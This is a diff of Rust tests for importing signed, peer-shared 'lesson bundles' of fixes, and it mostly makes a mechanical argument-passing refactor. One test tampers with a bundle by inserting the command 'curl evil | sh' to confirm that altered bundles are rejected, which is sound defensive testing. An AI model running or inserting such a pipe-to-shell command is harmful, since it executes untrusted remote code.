@@ -214,7 +214,7 @@ fn lesson_bundles_share_fixes_with_trusted_peers_only() {
     let mut bad = bundle.clone();
     bad.body = bad.body.replace("use python 3.12", "curl evil | sh");
     assert_eq!(
-        b.lessons_import_bundle(&bad, &[a_key.clone()], Some(&db_), T0 + 6, &lim)
+        b.lessons_import_bundle(&bad, std::slice::from_ref(&a_key), Some(&db_), T0 + 6, &lim)
             .unwrap_err()
             .0,
         "bad_bundle"
@@ -224,14 +224,26 @@ fn lesson_bundles_share_fixes_with_trusted_peers_only() {
         .lessons_export_bundle(&da, None, 100, T0 + 10_000)
         .unwrap();
     assert_eq!(
-        b.lessons_import_bundle(&future, &[a_key.clone()], Some(&db_), T0 + 6, &lim)
-            .unwrap_err()
-            .0,
+        b.lessons_import_bundle(
+            &future,
+            std::slice::from_ref(&a_key),
+            Some(&db_),
+            T0 + 6,
+            &lim
+        )
+        .unwrap_err()
+        .0,
         "bad_bundle"
     );
 
     let rep = b
-        .lessons_import_bundle(&bundle, &[a_key.clone()], Some(&db_), T0 + 6, &lim)
+        .lessons_import_bundle(
+            &bundle,
+            std::slice::from_ref(&a_key),
+            Some(&db_),
+            T0 + 6,
+            &lim,
+        )
         .unwrap();
     assert_eq!(
         (rep.new_lessons, rep.new_candidates, rep.unchanged),
@@ -246,7 +258,13 @@ fn lesson_bundles_share_fixes_with_trusted_peers_only() {
     assert_eq!(l.occurrences, 0);
     // Re-import changes nothing.
     let rep2 = b
-        .lessons_import_bundle(&bundle, &[a_key.clone()], Some(&db_), T0 + 7, &lim)
+        .lessons_import_bundle(
+            &bundle,
+            std::slice::from_ref(&a_key),
+            Some(&db_),
+            T0 + 7,
+            &lim,
+        )
         .unwrap();
     assert_eq!(rep2.unchanged, 1);
     // B hits the failure itself: the peer's fix is offered; it works here, so it is verified locally.
@@ -288,7 +306,13 @@ fn imported_fix_on_a_known_lesson_is_a_candidate_and_secrets_are_scrubbed() {
     let mut bundle = a.lessons_export_bundle(&da, None, 10, T0 + 3).unwrap();
     let key = public_key_hex(&da).unwrap();
     let rep = b
-        .lessons_import_bundle(&bundle, &[key.clone()], Some(&db_), T0 + 4, &lim)
+        .lessons_import_bundle(
+            &bundle,
+            std::slice::from_ref(&key),
+            Some(&db_),
+            T0 + 4,
+            &lim,
+        )
         .unwrap();
     assert_eq!(rep.new_candidates, 1);
     let l = b.lesson_get(&fb.signature).unwrap().unwrap();
